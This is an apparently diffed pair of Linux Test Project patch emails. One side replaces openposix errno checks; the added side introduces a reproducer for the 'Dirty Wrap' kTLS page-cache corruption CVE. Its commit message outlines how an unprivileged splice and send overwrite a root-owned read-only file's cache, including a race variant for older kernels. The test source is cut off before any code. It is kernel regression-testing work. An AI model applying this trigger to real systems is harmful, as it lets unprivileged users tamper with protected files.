@@ -1,138 +1,102 @@
 Received: from picard.linux.it (picard.linux.it [213.254.12.146])
 	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
-	 key-exchange X25519 server-signature ECDSA (prime256v1))
+	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 8DCB7606A33A
-	for <ltp@archiver.kernel.org>; Tue, 22 Dec 2026 17:30:24 +0000 (UTC)
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 1FFA7606A31A
+	for <ltp@archiver.kernel.org>; Tue, 22 Dec 2026 19:39:32 +0000 (UTC)
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=fail reason="signature verification failed" (2048-bit key, unprotected) header.d=hotmail.com header.i=@hotmail.com header.a=rsa-sha256 header.s=selector1 header.b=i1aIvpsE
+	dkim=pass (1024-bit key, unprotected) header.d=lists.linux.it header.i=@lists.linux.it header.a=rsa-sha256 header.s=picard header.b=Z+hdp6jI;
+	dkim=fail reason="signature verification failed" (2048-bit key, unprotected) header.d=suse.com header.i=@suse.com header.a=rsa-sha256 header.s=google header.b=NK/j+j1q
+DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/simple; d=lists.linux.it;
+ i=@lists.linux.it; q=dns/txt; s=picard; t=1797968370; h=to : date :
+ message-id : in-reply-to : references : mime-version : subject :
+ list-id : list-unsubscribe : list-archive : list-post : list-help :
+ list-subscribe : from : reply-to : content-type :
+ content-transfer-encoding : sender : from;
+ bh=07nSmTBWReN4B2slGfK4tIEyBuZ5k9ChSE285h0tvUw=;
+ b=Z+hdp6jI1WIEx54SV2IztoKZR7/8ybeC/q9/nwAz34h3tOat3oKZm6Uy/B8er4GlqW/t6
+ fUyUvTeXr9G2HbdJj6OYuiLq9mH9mZKdY0EtUeguYNtR1Z408M4OrOFNmGrA5QnSwPX2u8d
+ 0FRZ5zFzKmW5q0vG396yJq2uS3ut0gU=
 Received: from picard.linux.it (localhost [IPv6:::1])
-	by picard.linux.it (Postfix) with ESMTP id 434103EAB48
-	for <ltp@archiver.kernel.org>; Tue, 22 Dec 2026 18:30:23 +0100 (CET)
-Received: from in-5.smtp.seeweb.it (in-5.smtp.seeweb.it [217.194.8.5])
+	by picard.linux.it (Postfix) with ESMTP id 26B203E7169
+	for <ltp@archiver.kernel.org>; Tue, 22 Dec 2026 20:39:30 +0100 (CET)
+Received: from in-2.smtp.seeweb.it (in-2.smtp.seeweb.it
+ [IPv6:2001:4b78:1:20::2])
  (using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
  key-exchange X25519 server-signature ECDSA (secp384r1))
  (No client certificate requested)
- by picard.linux.it (Postfix) with ESMTPS id 57CA13EAB33
- for <ltp@lists.linux.it>; Tue, 22 Dec 2026 13:48:41 +0100 (CET)
-Received: from SY8PR01CU002.outbound.protection.outlook.com
- (mail-australiaeastazolkn190100000.outbound.protection.outlook.com
- [IPv6:2a01:111:f403:d40d::])
- (using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
- key-exchange ECDHE (secp384r1) server-signature RSA-PSS (2048 bits)
- server-digest SHA256) (No client certificate requested)
- by in-5.smtp.seeweb.it (Postfix) with ESMTPS id 49285600818
- for <ltp@lists.linux.it>; Tue, 22 Dec 2026 13:48:40 +0100 (CET)
-ARC-Seal: i=1; a=rsa-sha256; s=arcselector10001; d=microsoft.com; cv=none;
- b=prnbawvboEurHT0I1RTZE8O/+/VGH2dSM3EO1F6Pw7utEb9XwMSS3HyQIC+1nn7QpvBVblyk51lH2554FXE7+Ray+8HUeLtjdp3H36upwcBQnv9JXBduRLZEE7afGTVI9ltCh/R4E1kqzptpdVVgHpvnDH5O7y9m9a4CzozFh/6BJbZxGeOdi95093mFiQF+MhNJKnHuTIyFdTd6FzP6qJDRLb/rw6VC5Lae5zAnHmKJ1FqdNp3rcIYZ9pQE2OR96jSaua8eKhhjKksK0n0SHT5UC+I9E/yFpzphkfM+4AlgP71qXGj7Qr+Ej+jCjHIYoFaCA8vY8vMPogLAHxgX/w==
-ARC-Message-Signature: i=1; a=rsa-sha256; c=relaxed/relaxed; d=microsoft.com; 
- s=arcselector10001;
- h=From:Date:Subject:Message-ID:Content-Type:MIME-Version:X-MS-Exchange-AntiSpam-MessageData-ChunkCount:X-MS-Exchange-AntiSpam-MessageData-0:X-MS-Exchange-AntiSpam-MessageData-1;
- bh=6BuCsoFkdZ9MYExjUoOWiWMANU8UGpfj/WsT5Rnfwdw=;
- b=AfUqqbWeiN1963VuPTIweAi81ropBlkRXFLlqHgx66lmpOmgksTnwQEIchwXGWu9hm76JIe47Ot9i6+WWKYRUEnGomp73ELW6XUxbqSJcH/CBV8wgrhHZp0mdXIvQboA43rIg6WubyxY5EaNC4zKBBh4WMqwI3wuwYemS0jaGQwUynh3A/+HVSdXuG4K2nvL3z9AX8tF6JFBqwNbYKwCTOISb0+2Vo3eLF21Xgz2oHf0X9cyn0s+wGjw0ztAdpjzg92ZjZjhHwEORy2ztU6IxxeEExDdVH7V5eeIh5Jfo8p5O8MTwzyvBNt/hLVs0rEfWhQgg84SVemD/qTDOluvcg==
-ARC-Authentication-Results: i=1; mx.microsoft.com 1; spf=none; dmarc=none;
- dkim=none; arc=none
-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed; d=hotmail.com;
- s=selector1;
- h=From:Date:Subject:Message-ID:Content-Type:MIME-Version:X-MS-Exchange-SenderADCheck;
- bh=6BuCsoFkdZ9MYExjUoOWiWMANU8UGpfj/WsT5Rnfwdw=;
- b=i1aIvpsEz05m6v/FqUDT1ZMZWhddtk6OWQUIGV04o6mdXo/4gBSsLWpq1XnRJn4wkCIZvRTFw18zxT10AiVo1vY4G0jLnel2kdIMgrxv2SeyKyafi5j9ejrSzZxUhLskNonSMYLTPxkYdAKdHLqxPxSl/YXNWDkSp9A/X9NevwPqUHocC/GgMKoqmz/Tn+fS0Tf01QuqOUB8NaTEPa2dRaXD8LIb9RbWM/TOq4ZXl1KoPMmzAmNQS8HCiA8BkEwi96Z6CorDnZ1P144hwwZFPrAKP1sEOS0i6zSbLMgR3p4VAoFAG6FwGcBT9LuW8L8QdX5QKFsZmofpiopKAGFPoA==
-Received: from SY8P300MB0966.AUSP300.PROD.OUTLOOK.COM (2603:10c6:10:296::20)
- by SY8P300MB0134.AUSP300.PROD.OUTLOOK.COM (2603:10c6:10:263::9) with
- Microsoft SMTP Server (version=TLS1_2,
- cipher=TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384) id 15.21.731.13; Tue, 22 Dec
- 2026 12:48:36 +0000
-Received: from SY8P300MB0966.AUSP300.PROD.OUTLOOK.COM
- ([fe80::f75f:ee88:7121:b008]) by SY8P300MB0966.AUSP300.PROD.OUTLOOK.COM
- ([fe80::f75f:ee88:7121:b008%4]) with mapi id 15.21.0731.011; Tue, 22 Dec 2026
- 12:48:36 +0000
-From: yang lei <yanglei_fage@hotmail.com>
-To: "ltp@lists.linux.it" <ltp@lists.linux.it>
-Thread-Topic: [PATCH 4/4] openposix: Check scheduler query results before
- comparing values
-Thread-Index: AQHdkhLCo8d/lvmLFEaY1SN1Ezs+sw==
-Date: Tue, 22 Dec 2026 12:48:36 +0000
-Message-ID: <cbbbb7394cc38f16352325c5ff338dfb267dfcae.1797942494.git.yanglei_fage@hotmail.com>
-References: <cover.1797942494.git.yanglei_fage@hotmail.com>
-In-Reply-To: <cover.1797942494.git.yanglei_fage@hotmail.com>
-Accept-Language: zh-CN, en-US
-Content-Language: en-US
-X-MS-Has-Attach: 
-X-MS-TNEF-Correlator: 
-x-ms-publictraffictype: Email
-x-ms-traffictypediagnostic: SY8P300MB0966:EE_|SY8P300MB0134:EE_
-x-ms-office365-filtering-correlation-id: 687b75bd-f2c4-48a6-b124-08df6029e501
-x-microsoft-antispam: BCL:0;
- ARA:14566002|19110799012|25031999004|12121999013|15080799012|41001999006|31061999003|8062599012|38102599003|24021099003|51005399006|8060799015|25010399006|440099028|3412199025|102099032|40105399003;
-x-microsoft-antispam-message-info: =?us-ascii?Q?HaCoXbgfbyZiVpYEwSM1XIgWJ/CpJBCmYS8jEbjR/VeuAlkJaeBhfJxxD4yj?=
- =?us-ascii?Q?iokBkxVD9IRELAQNNRF3W1Jfvz6hydi3J8Qy1u5CWLj06Gz0y5nVl+OGhoFH?=
- =?us-ascii?Q?P6+ERsVKdl7/dsjf8xvSTHlKBt+0A4phZzDeGjs5nqCUnnm8aXX12YcjUuVi?=
- =?us-ascii?Q?/DeO4CNK8AdlAFzxwBWGg81pRt/aNvnkfA+fkxOaqN0yrzxaptVLLvo6ZW+R?=
- =?us-ascii?Q?Q8WYtc0hRuUE40x5ezP/APNZnBx/rP4fcSqDaO13pFBX5KqF1fjA9zYXlNQA?=
- =?us-ascii?Q?niZNNoFZ2srIpj/z4PAPX5zOQAK7UHRt+snegQAOmUBTl/Hynny+BZC7HQvV?=
- =?us-ascii?Q?LcyvlVyP85NzEHVyzyUBy8141iBPtKO1ixzZPliaPAsBoy2jihMDCtVrOOmt?=
- =?us-ascii?Q?OIAE7F6sIPIW7geldCevXpIo62l/lPgAbm27w90UJ6lKMGdOmHd8Lzb8tG1o?=
- =?us-ascii?Q?xydGrDubtrlHQdDDQWI7FbFN0QFKuHkTT1AwX7FogbHL+qHICymzovYgwCkA?=
- =?us-ascii?Q?Pe0UFyR4gK3nFNOFh+82/kXQwueepRFiM8s45ug0sXjYPGKobcKdDw5OdDdF?=
- =?us-ascii?Q?VbKcvyk895wItF4nyE2KUgUUvGcf2mKTtbPYnO2HwOREcB2MI9tsfBArbwEK?=
- =?us-ascii?Q?asoux6KW8EkAFhUYB+jsc7mv8I8utIFrgJ1O+qcLNMr9n+7E4YH68lyeXu11?=
- =?us-ascii?Q?hHClF78fTegPfBVFEeq6vP3JWuIHbfuyAv8Es2Hqx58UbytIethghEQV7FjN?=
- =?us-ascii?Q?+1uC6MyBDGGDrJN1qOyjjDqozUAZSTdUOQFGT7BFCOgp+Cl2gJexuPQf3VyI?=
- =?us-ascii?Q?oVz6WrPgx2yC/UXdpcxrRrUNYzAyr6kuHFa+VJyHMo/hpXNtjok9W5J9nw7s?=
- =?us-ascii?Q?A0c5qDFdh9A27Ich50SMArjbM7I6HujwjiGTdTozec9MBUN97lXseoZxzr9t?=
- =?us-ascii?Q?8J9MK6w0AGbcfKXB3UInGUngK9C6vkQgna7I99ZW3J7+gNj9LjYjoQAtpcF6?=
- =?us-ascii?Q?qRyairEUzOyhttAl5aBVYZHK73r6Ygb3hCRjRwl98Q4doPmhykWQKv3pC2F2?=
- =?us-ascii?Q?71fWRDhk?=
-x-ms-exchange-antispam-messagedata-chunkcount: 1
-x-ms-exchange-antispam-messagedata-0: =?us-ascii?Q?rQjiQ0Dk9uP5lGrck7c7e0I0zTBqCK0calXYCJyv5YfbGqOoPvI8lzXZYLII?=
- =?us-ascii?Q?u1O9iD6scMhaljiRyvHycwwOLYVn8Zq/wKL3x7RMqNhnUzmdhCPKMdYbIOuU?=
- =?us-ascii?Q?1/c+q1C8HC7/E6T7SinKJtd0WLvV5wJ+eYQavmS/4TJnuSfpCdYCoyAIbPSB?=
- =?us-ascii?Q?X7WrIOTrPncDe6unDPAtX08TcU+ZDy0er8K7FbyOeHACRHgUUxeGACuIdUFY?=
- =?us-ascii?Q?ZXg41kUcMRCC6kxv4ud2B/idE6fwQcDFx1PO0VLuXGdLLDJqzXT3NAiLuejJ?=
- =?us-ascii?Q?LFzAzeVYdYjNGSt81ouCjux0uQgSSWSECop7WmM3HUb/FOCn+nBMOXvIsRf+?=
- =?us-ascii?Q?ah2gjXIsuEE2fuqtEnyCUAmZVHvLnLoj+2jAol2hev260obx2TZeyrY1U6Wf?=
- =?us-ascii?Q?7bwRw9E8IgWkb8sIQa06RHvJjySaZiMiiDEBr//zhl+2jAnhE9+0XrMou1WD?=
- =?us-ascii?Q?mPhqSMNjbvuJ1GNmp3vswA9xAf/x7/liMOrkwpNuQwYugIMkdwnr4a7JrHeW?=
- =?us-ascii?Q?NSyf7MvitZXpDA+T2U3CTnaOQvYGaFylQHE0VcOhDgLe1q4ALIos3c2q8ycA?=
- =?us-ascii?Q?fd9ag8z8gqdPZjKvX4NNA2pdJ7JpmlsH7dJLMhEakDBT5syZhCJso4iOakyZ?=
- =?us-ascii?Q?h7SOi1vI+qexd04ZggIume9LBDjfl1NZXpSN/N7a9O5e9UXDwMJSgw/jd6tk?=
- =?us-ascii?Q?zsVktQrqXXh76vhygK8hrPNay46X9wcKDcb1dvrLwb7zUfQel2eeHN1AB3wh?=
- =?us-ascii?Q?tfuG4h/gFg18XW7oivq0B88cah3vpf2nybEB4Vl47DSR5vTnZHQjzeynpIIX?=
- =?us-ascii?Q?c5y84qhI9xUaYhANZRjXT2WEmWnj8oo1SAU2tohjYFs9DywvPAOuzqFeWOeV?=
- =?us-ascii?Q?SVemDeAiyXNyHrVvuN4W2GKDgaOH21SHHRYUfbRj+vmmrnHxgrQoMeABn+a2?=
- =?us-ascii?Q?tzb5DFMW66b8oY+S/pXDBuNglpjmIHZSDfY4EM42Xga+Br/NCZJhKDfhzoJy?=
- =?us-ascii?Q?2N7/Gf6brLqtTYhH100HBFZHhtGZsA3aZfA0CRguBbk+KJEccG7MobaqB2uo?=
- =?us-ascii?Q?DrmafDyfRPn2am/mKMz7uwXTXGq2RZ3vj1d8Pdw+zdRE+cDlqUcX3rBK7gEt?=
- =?us-ascii?Q?sonqFihfIzvSKWA4gU7zlw+9RCDUuRfdN8xOQ3haFtT+HKU4ntk410NY7ta+?=
- =?us-ascii?Q?l9hQ7hWyvEVmurRj61BRvi9waVUSGS4CvJC7e2Fb1oW/IV9zWNKZv8ksiPZ1?=
- =?us-ascii?Q?MI0pCmqa9t2y5FDmvbEzAraj/nd495++MPVvN3bCBVGuayAWe1pJNRA4ivNw?=
- =?us-ascii?Q?ZBaZ97hDDJNVPYqH4ag8auFC8+m/1Tl3z98xZohtkbJaF6pnQD+61bdtVw/k?=
- =?us-ascii?Q?ceUKDLprSWF1qSeDotxlx9S6BSi6?=
-Content-ID: <E56EAC06C9A541408522FBB9B82F6434@AUSP300.PROD.OUTLOOK.COM>
+ by picard.linux.it (Postfix) with ESMTPS id 909F03E6AAF
+ for <ltp@lists.linux.it>; Tue, 22 Dec 2026 20:39:04 +0100 (CET)
+Received: from mail-wm1-x330.google.com (mail-wm1-x330.google.com
+ [IPv6:2a00:1450:4864:20::330])
+ (using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
+ key-exchange X25519 server-signature RSA-PSS (2048 bits) server-digest SHA256)
+ (No client certificate requested)
+ by in-2.smtp.seeweb.it (Postfix) with ESMTPS id 5B2DA60022B
+ for <ltp@lists.linux.it>; Tue, 22 Dec 2026 20:39:03 +0100 (CET)
+Received: by mail-wm1-x330.google.com with SMTP id
+ 5b1f17b1804b1-4bc37c1b6deso11327985e9.3
+ for <ltp@lists.linux.it>; Tue, 22 Dec 2026 11:39:03 -0800 (PST)
+DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
+ d=suse.com; s=google; t=1797968343; x=1798573143; darn=lists.linux.it;
+ h=content-transfer-encoding:mime-version:references:in-reply-to
+ :message-id:date:subject:cc:to:from:from:to:cc:subject:date
+ :message-id:reply-to:content-type;
+ bh=+SX7tPG8sWBJcf4C1mwSwZ/IJr+R76/O7dx4tQfS4JA=;
+ b=NK/j+j1qwm8VmyZbLe9CehQJJedBIZhjQ3kWUCiarWZv3GklsfQpMMAtlIieFqQ030
+ eB7Nh6nYh7t1dBpiuesmI4V7PM9XL8p2IVDdM/JXJ09IpS8i2xfJe4w4R4bTEJk/C/rz
+ Ga2vMkr5SpH7IiWIbF+gEmt3m9dsxNscAY7hfS2nOvlTh4FpWBACJf2LOvftIrcXUPS6
+ luuQrraYne+WPuaIenYYldJ1pT0xitTIlyXm+G55TaVIl50Fk4uDGPKFebnB8tRPWX7u
+ KatLmS/Z9bjxa39Agf6Mr0CubUupkVADwZP1+WOgtZ03KqlGnkNxVPUdDAlUNT33eHcH
+ IpFw==
+X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
+ d=1e100.net; s=20260707; t=1797968343; x=1798573143;
+ h=content-transfer-encoding:mime-version:references:in-reply-to
+ :message-id:date:subject:cc:to:from:x-gm-gg:x-gm-message-state:from
+ :to:cc:subject:date:message-id:reply-to:content-type;
+ bh=+SX7tPG8sWBJcf4C1mwSwZ/IJr+R76/O7dx4tQfS4JA=;
+ b=o9sGtkXALjpBEkYfdCWiFcVJDVjzFqFAF7YH/JDB+y2uIpy+CPuKGJSLqJnsBb3L6p
+ ln8bK8X/yqo1TCQCA3P+ZrD7haqP0zScZmTBQOdoXMNR/6H0ThkrC0TsK1LuVc7SK2jm
+ vhkZUnZxNy8zvEd8Q+qjvzQSJ3zpB1MvwzGY/LUhNDGbu/OLpI6p5M1cFqQGVUzjERU6
+ 4lI1MxrMuMexm33v/WTVtwSjzb823bjg74yocAN9yi+r1reJBbs/6n9fJbp8+25gCwdD
+ J850Nmy1fVEHhtu9XLF0Yx71lQiRmBAj2GYRwMIy9vzspU3Fs4F874Qj/VL5GTDIWNL6
+ b7tg==
+X-Gm-Message-State: AB4q+uGtEWNuCee4V+NrDcMQUoUgvtuxyXQpqpL8A8sdwzQ7XCd/Ut45
+ cgSMxk/Xjg5251OXLYYyieuF6eljFNlOGMD911Ezpy4VmwGW6IBLroRMr+v2fEi6cTNT3svRMG1
+ lQW05lp0=
+X-Gm-Gg: AZFdTZdxJmRx3lli3V9fk0fdZITeiLoDqzWX5WaM5MfjA3LEMh5e4hI4XIwC9sm2Pmd
+ 0xe6mgbvOtWqlmBI/UoXszAR5IALexRX52c3kWn5lqPC7YYPeOq8tXRw5VV+i2Rdj933Jlr+FgA
+ nCy6p2qGE3iZ4PdQpAIdOoeJCt4irf9awabEBRcpqwlxamgf7jiJCSY7LPUBZCM5Aj8GcRkz72x
+ Wn+uw6V1fZBQljlto46VgpZRqNHmR3dNBYpZk85O/hXYMumpJYCZ45SNwi5ac2fig0ng3QKcO70
+ Z62Db2GGNwy7NehegD/8k9+am5OLg851tyf+XTiGHroGCNmQFJzWc73GQ6N7P6ZgQYai87oHLYO
+ wtDkV9PkMbv+0HN0so2FkVkuvgEfy9eyz4xyAq1f5CboCwWh7+j7+i8gIx5C5dc5xpjZGc5tkIn
+ iauZ/X7TLTmtRbK34TvxzHad4tvQGiYlXhtVs5LubhnH5mA2YRAAm/buWZ+JAJQxTZlZQH9dfEo
+ 6Q5I283gf0y4Jzd8VNtKErvKsOlrJbAl0y8zrztGKCEqxPMX5EbNI4OdDVTJ18l9ertxyqdW6tA
+ /F2mn3XDOkgTChNNAmNwbmdTInbeTPxDNaDpGfco5pvWj8PBHw==
+X-Received: by 2002:a05:600c:8692:b0:4bd:d4b4:caf with SMTP id
+ 5b1f17b1804b1-4bdd522ffa5mr20467155e9.11.1797968342488; 
+ Tue, 22 Dec 2026 11:39:02 -0800 (PST)
+Received: from localhost ([176.114.240.8]) by smtp.gmail.com with ESMTPSA id
+ 5b1f17b1804b1-4bdae2f8c51sm315357485e9.6.2026.12.22.11.39.02
+ (version=TLS1_3 cipher=TLS_AES_256_GCM_SHA384 bits=256/256);
+ Tue, 22 Dec 2026 11:39:02 -0800 (PST)
+To: ltp@lists.linux.it
+Date: Tue, 22 Dec 2026 20:38:19 +0100
+Message-ID: <20261222193901.336600-1-avinesh.kumar@suse.com>
+X-Mailer: git-send-email 2.56.1
+In-Reply-To: <ayo607FJC9L2KCPi@linux.dev>
+References: <ayo607FJC9L2KCPi@linux.dev>
 X-Archived-By: <archiver.kernel.org>
 MIME-Version: 1.0
-X-OriginatorOrg: sct-15-20-9412-4-msonline-outlook-4606f.templateTenant
-X-MS-Exchange-CrossTenant-AuthAs: Internal
-X-MS-Exchange-CrossTenant-AuthSource: SY8P300MB0966.AUSP300.PROD.OUTLOOK.COM
-X-MS-Exchange-CrossTenant-RMS-PersistedConsumerOrg: 00000000-0000-0000-0000-000000000000
-X-MS-Exchange-CrossTenant-Network-Message-Id: 687b75bd-f2c4-48a6-b124-08df6029e501
-X-MS-Exchange-CrossTenant-originalarrivaltime: 22 Dec 2026 12:48:36.1557 (UTC)
-X-MS-Exchange-CrossTenant-fromentityheader: Hosted
-X-MS-Exchange-CrossTenant-id: 84df9e7f-e9f6-40af-b435-aaaaaaaaaaaa
-X-MS-Exchange-CrossTenant-rms-persistedconsumerorg: 00000000-0000-0000-0000-000000000000
-X-MS-Exchange-Transport-CrossTenantHeadersStamped: SY8P300MB0134
-X-Spam-Status: No, score=-10.8 required=3.0 tests=BAYES_00,DKIM_INVALID,
-	DKIM_SIGNED,FREEMAIL_FORGED_FROMDOMAIN,FREEMAIL_FROM,
-	HEADER_FROM_DIFFERENT_DOMAINS,INCLUDES_CR_TRAILER,INCLUDES_PATCH,
-	MAILING_LIST_MULTI,SPF_HELO_PASS,SPF_PASS autolearn=ham
-	autolearn_force=no version=4.0.1
+X-Spam-Status: No, score=-19.1 required=3.0 tests=BAYES_00,DKIM_SIGNED,
+	DKIM_VALID,DKIM_VALID_AU,DKIM_VALID_EF,INCLUDES_CR_TRAILER,
+	INCLUDES_PATCH,MAILING_LIST_MULTI,SPF_HELO_PASS,SPF_PASS,
+	USER_AGENT_GIT autolearn=ham autolearn_force=no version=4.0.1
 X-Spam-Checker-Version: SpamAssassin 4.0.1 (2024-03-26) on
 	aws-us-west-2-korg-listserv-alma10-1
-X-Virus-Scanned: clamav-milter 1.0.9 at in-5.smtp.seeweb.it
+X-Virus-Scanned: clamav-milter 1.0.9 at in-2.smtp.seeweb.it
 X-Virus-Status: Clean
-X-Mailman-Approved-At: Tue, 22 Dec 2026 18:26:51 +0100
-Subject: [LTP] [PATCH 4/4] openposix: Check scheduler query results before
- comparing values
+Subject: [LTP] [PATCH v3] cve: Add Dirty Wrap kTLS page-cache corruption test
 X-BeenThere: ltp@lists.linux.it
 X-Mailman-Version: 2.1.29
 Precedence: list
@@ -142,241 +106,670 @@ List-Post: <mailto:ltp@lists.linux.it>
 List-Help: <mailto:ltp-request@lists.linux.it?subject=help>
 List-Subscribe: <https://lists.linux.it/listinfo/ltp>,
  <mailto:ltp-request@lists.linux.it?subject=subscribe>
+From: Avinesh Kumar via ltp <ltp@lists.linux.it>
+Reply-To: Avinesh Kumar <avinesh.kumar@suse.com>
 Content-Type: text/plain; charset="us-ascii"
 Content-Transfer-Encoding: 7bit
 Sender: "ltp" <ltp-bounces+ltp=archiver.kernel.org@lists.linux.it>
 
-Successful scheduler queries can leave errno unchanged. Check each
-return value directly and report unexpected values without using
-errno. Reject unchanged priority outputs before comparing them so
-two missing results cannot pass.
+From: Avinesh Kumar <avinesh.kumar@suse.com>
 
-Signed-off-by: Lei Yang <yanglei_fage@hotmail.com>
+Add a reproducer for CVE-2026-145930 ("Dirty Wrap"), a kTLS bug that
+lets an unprivileged user overwrite the page cache of a file it can
+only read. A send() after splice() may write into the spliced pages
+because the splice path leaves the record's copy cursor in a state that
+sk_msg_clone() does not account for when it coalesces the cloned range
+with the last ring entry.
+
+The test splices a private root-owned 0444 file into a kTLS record,
+forces the coalescing with a 16-byte splice (the AEAD tag size) and
+checks whether the following send() modifies the file's page cache.
+The file is fsynced before the attack so the corrupted page is never
+dirty and cannot be written back to disk.
+
+Kernels with splice_to_socket() (v6.5 and newer) are triggered
+deterministically. On older kernels the record is closed at the end of
+the splice, so the same ring layout is built by racing a helper thread's
+send() against the splice page feeds. A runtime probe of the record-open
+behaviour selects the trigger. The race can lose even on a vulnerable
+kernel, and on older kernels a lost race cannot be told apart from a
+fixed one, so a race run without a hit passes after the runtime budget
+and reports the remaining uncertainty only as a debug message.
+
+The test needs root only to create the target file; the attack itself
+runs as the nobody user.
+
+Fixed by 80a141905909 ("tls: set the copy cursor before cloning
+plaintext") in v7.4-rc6.
+
+Signed-off-by: Avinesh Kumar <avinesh.kumar@suse.com>
 ---
- .../interfaces/sched_getparam/1-1.c           | 20 +++++----------
- .../interfaces/sched_getparam/2-1.c           | 25 +++++++++++++------
- .../interfaces/sched_getparam/3-1.c           | 23 ++++++++---------
- .../interfaces/sched_getscheduler/1-1.c       | 20 ++++++++-------
- .../interfaces/sched_getscheduler/3-1.c       |  7 +-----
- .../interfaces/sched_getscheduler/4-1.c       | 15 +++--------
- 6 files changed, 50 insertions(+), 60 deletions(-)
+changed in v3:
+- removed pin_to_cpu() and bind the helper's CPU from setup_race()
+using tst_bind_to_cpu().
+- removed some obvious comments.
+ runtest/cve               |   1 +
+ testcases/cve/.gitignore  |   1 +
+ testcases/cve/Makefile    |   2 +-
+ testcases/cve/dirtywrap.c | 572 ++++++++++++++++++++++++++++++++++++++
+ 4 files changed, 575 insertions(+), 1 deletion(-)
+ create mode 100644 testcases/cve/dirtywrap.c
 
-diff --git a/testcases/open_posix_testsuite/conformance/interfaces/sched_getparam/1-1.c b/testcases/open_posix_testsuite/conformance/interfaces/sched_getparam/1-1.c
-index c343b9361..8be441193 100644
---- a/testcases/open_posix_testsuite/conformance/interfaces/sched_getparam/1-1.c
-+++ b/testcases/open_posix_testsuite/conformance/interfaces/sched_getparam/1-1.c
-@@ -14,5 +14,4 @@
- #include <stdio.h>
- #include <sched.h>
--#include <errno.h>
- #include <unistd.h>
- #include "posixtest.h"
-@@ -27,16 +26,9 @@ int test_main(int argc PTS_ATTRIBUTE_UNUSED, char **argv PTS_ATTRIBUTE_UNUSED)
- 	result = sched_getparam(getpid(), &param);
+diff --git a/runtest/cve b/runtest/cve
+index 0fe25cd835fc..3d58834a163c 100644
+--- a/runtest/cve
++++ b/runtest/cve
+@@ -88,6 +88,7 @@ cve-2023-1829 tcindex01
+ cve-2023-0461 setsockopt10
+ cve-2023-31248 nft02
+ cve-2023-52879 fanotify25
++cve-2026-145930 dirtywrap
+ cve-2026-43499 ghostlock
+ cve-2026-53362 setsockopt11
+ cve-2026-64600 refluxfs
+diff --git a/testcases/cve/.gitignore b/testcases/cve/.gitignore
+index 58246fd2d744..eff7d7ff6f0f 100644
+--- a/testcases/cve/.gitignore
++++ b/testcases/cve/.gitignore
+@@ -20,3 +20,4 @@ ghostlock
+ pwnescape
+ refluxfs
+ sctphantom
++dirtywrap
+diff --git a/testcases/cve/Makefile b/testcases/cve/Makefile
+index c7c160a1b129..7e4b44c92fd4 100644
+--- a/testcases/cve/Makefile
++++ b/testcases/cve/Makefile
+@@ -9,7 +9,7 @@ CFLAGS			+= -D_GNU_SOURCE
  
--	if (result == 0 && param.sched_priority != -1 && errno == 0) {
--		printf("Test PASSED\n");
--		return PTS_PASS;
--	}
--
- 	if (result != 0) {
--		printf("Return code is not zero.\n");
--		return PTS_FAIL;
--	}
--
--	if (errno != 0) {
--		perror("Unexpected error");
-+		if (result == -1)
-+			perror("sched_getparam");
-+		else
-+			printf("sched_getparam returned %d instead of 0.\n", result);
- 		return PTS_FAIL;
- 	}
-@@ -47,5 +39,5 @@ int test_main(int argc PTS_ATTRIBUTE_UNUSED, char **argv PTS_ATTRIBUTE_UNUSED)
- 	}
+ stack_clash:	CFLAGS += -fno-optimize-sibling-calls -Wno-infinite-recursion
  
--	printf("This code should not be executed.\n");
--	return PTS_UNRESOLVED;
-+	printf("Test PASSED\n");
-+	return PTS_PASS;
- }
-diff --git a/testcases/open_posix_testsuite/conformance/interfaces/sched_getparam/2-1.c b/testcases/open_posix_testsuite/conformance/interfaces/sched_getparam/2-1.c
-index e4a774329..53461ac99 100644
---- a/testcases/open_posix_testsuite/conformance/interfaces/sched_getparam/2-1.c
-+++ b/testcases/open_posix_testsuite/conformance/interfaces/sched_getparam/2-1.c
-@@ -14,5 +14,4 @@
- #include <stdio.h>
- #include <sched.h>
--#include <errno.h>
- #include <unistd.h>
- #include "posixtest.h"
-@@ -23,15 +22,27 @@ int test_main(int argc PTS_ATTRIBUTE_UNUSED, char **argv PTS_ATTRIBUTE_UNUSED)
- 	struct sched_param param0;
- 	struct sched_param param1;
--	int result0;
--	int result1;
-+	int result;
+-cve-2014-0196 cve-2016-7117 cve-2017-2671 cve-2017-17052 cve-2017-17053 ghostlock refluxfs:  CFLAGS += -pthread
++cve-2014-0196 cve-2016-7117 cve-2017-2671 cve-2017-17052 cve-2017-17053 ghostlock refluxfs dirtywrap:  CFLAGS += -pthread
+ cve-2014-0196 cve-2016-7117 cve-2017-2671:  LDLIBS += -lrt
  
- 	param0.sched_priority = -1;
- 	param1.sched_priority = -1;
- 
--	result0 = sched_getparam(0, &param0);
--	result1 = sched_getparam(getpid(), &param1);
-+	result = sched_getparam(0, &param0);
-+	if (result == 0)
-+		result = sched_getparam(getpid(), &param1);
- 
--	if (result0 == result1 &&
--	    param0.sched_priority == param1.sched_priority && errno == 0) {
-+	if (result != 0) {
-+		if (result == -1)
-+			perror("sched_getparam");
-+		else
-+			printf("sched_getparam returned %d instead of 0.\n", result);
-+		return PTS_FAIL;
+ ifneq ($(ANDROID),1)
+diff --git a/testcases/cve/dirtywrap.c b/testcases/cve/dirtywrap.c
+new file mode 100644
+index 000000000000..4a335188296c
+--- /dev/null
++++ b/testcases/cve/dirtywrap.c
+@@ -0,0 +1,572 @@
++// SPDX-License-Identifier: GPL-2.0-or-later
++/*
++ * Copyright (c) 2026 Avinesh Kumar <avinesh.kumar@suse.com>
++ */
++
++/*\
++ * CVE-2026-145930
++ *
++ * Test for Dirty Wrap, a page cache corruption in the software kTLS send
++ * path. A TLS record is built from a ring of scatter-gather entries. Entries
++ * added by :manpage:`splice(2)` point directly at pages the caller may only
